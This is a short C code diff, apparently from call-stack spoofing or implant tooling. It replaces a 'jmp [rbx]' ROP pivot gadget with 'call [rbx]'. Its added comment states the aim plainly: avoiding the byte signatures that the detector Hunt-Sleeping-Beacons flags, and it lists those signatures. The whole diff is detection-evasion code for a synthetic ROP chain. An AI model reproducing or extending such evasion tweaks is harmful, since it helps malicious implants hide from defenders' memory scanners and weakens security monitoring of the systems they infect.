@@ -6,7 +6,13 @@
 // clang-format on
 #define spoof_arg(x) (ULONG_PTR)(x)
 
-#define JMP_RBX 9215           /* 0x23ff little-endian : ff 23 (jmp [rbx]) */
+/* Pivot transfer for the synthetic ROP chain. `call [rbx]` (ff 13) reads the
+ * same [rbx] target as the classic `jmp [rbx]` (ff 23) but pushes a return
+ * address first. The desync `restore` path reloads RSP from RBP, so the extra
+ * slot is discarded. Hunt-Sleeping-Beacons marks a frame address whose bytes
+ * are one of the jmp-deref forms (ff 23, ff 65 00, ff 27, ff 26, 41 ff 24 24,
+ * 41 ff 65 00, 41 ff 26, 41 ff 27); ff 13 is not among them. */
+#define PIVOT_CALL_RBX 0x13ffu /* ff 13 : call qword ptr [rbx] */
 #define ADD_RSP_0x38 952402760 /* 4883c438 reversed : 38c48348 */
 #define RET 0xc3
 
